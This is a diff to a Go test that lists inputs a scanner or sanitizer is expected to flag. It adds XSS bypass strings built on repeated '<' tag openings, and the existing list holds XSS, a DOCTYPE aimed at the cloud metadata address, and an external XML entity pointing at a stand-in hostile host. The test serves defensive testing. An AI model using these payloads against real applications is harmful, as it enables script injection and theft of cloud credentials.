@@ -6,6 +6,10 @@ import "testing"
 // abrupt comment closings.
 func TestActiveScannerAudit2Bypasses(t *testing.T) {
 	bad := []string{
+		// R2-S3-01: repeated '<' tag-open reconsumption bypasses.
+		`<<script>alert(1)</script>`,
+		`<<img src=x onerror=alert(1)>`,
+		`<<<svg/onload=alert(1)>`,
 		`<html><head><style/></head><body><script>alert(1)</script></body></html>`,
 		`<!DOCTYPE book SYSTEM "http://169.254.169.254/latest/meta-data/"><html><body>x</body></html>`,
 		`<!DOCTYPE book [<!ENTITY x PUBLIC "-//X//EN" "http://evil.invalid/x">]><html><body>&x;</body></html>`,
